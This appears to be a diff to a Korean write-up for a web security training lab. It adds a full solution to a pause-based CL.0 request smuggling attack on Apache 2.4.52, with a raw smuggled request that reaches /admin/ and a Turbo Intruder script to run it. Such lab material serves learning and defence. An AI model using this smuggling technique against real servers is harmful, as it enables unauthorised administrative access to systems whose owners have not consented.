@@ -12,8 +12,36 @@
 
 ## 풀이
 
-요청 전송 중 의도적 지연으로 프론트/백엔드의 타임아웃·버퍼 처리 차이를 악용.
+Apache 2.4.52의 pause 기반 CL.0: 서버 수준 리다이렉트를 일으키는 엔드포인트에서, 헤더 종료 후 본문 전송을 지연(pause)시키면 프런트엔드가 본문을 다음 요청으로 오해한다.
+
+1. 서버 헤더가 Apache 2.4.52임을 확인한다. `GET /resources`(슬래시 없이)가 `/resources/`로 리다이렉트됨을 확인한다.
+2. 그 요청을 Turbo Intruder로 보내 POST로 바꾸고 `Connection: keep-alive`, 본문에 완전한 `GET /admin/` 요청을 넣는다:
+
+```
+POST /resources HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Cookie: session=YOUR-SESSION-COOKIE
+Connection: keep-alive
+Content-Type: application/x-www-form-urlencoded
+Content-Length: CORRECT
+
+GET /admin/ HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+3. 헤더 끝(`\r\n\r\n`)에서 61초 일시정지하도록 Turbo Intruder 스크립트로 같은 요청을 두 번 큐잉한다:
+
+```python
+def queueRequests(target, wordlists):
+    engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=1,
+                           requestsPerConnection=500, pipeline=False)
+    engine.queue(target.req, pauseMarker=['\r\n\r\n'], pauseTime=61000)
+    engine.queue(target.req)
+```
+
+4. 리다이렉트가 발생하는 동안 지연으로 인해 백엔드가 본문의 `GET /admin/`을 별도 요청으로 처리 → 관리자 응답을 얻어 carlos를 삭제한다.
 
 ## 포인트
 
-- 고급 랩. 타이밍이 핵심이라 자동화 도구/스크립트가 필요하다.
+- Pause 기반 CL.0: 본문 전송을 늦추면 프런트엔드가 헤더까지만 전달하고 본문을 "다음 요청"으로 흘려 디싱크가 발생.
+- 서버 수준 리다이렉트 엔드포인트가 트리거.
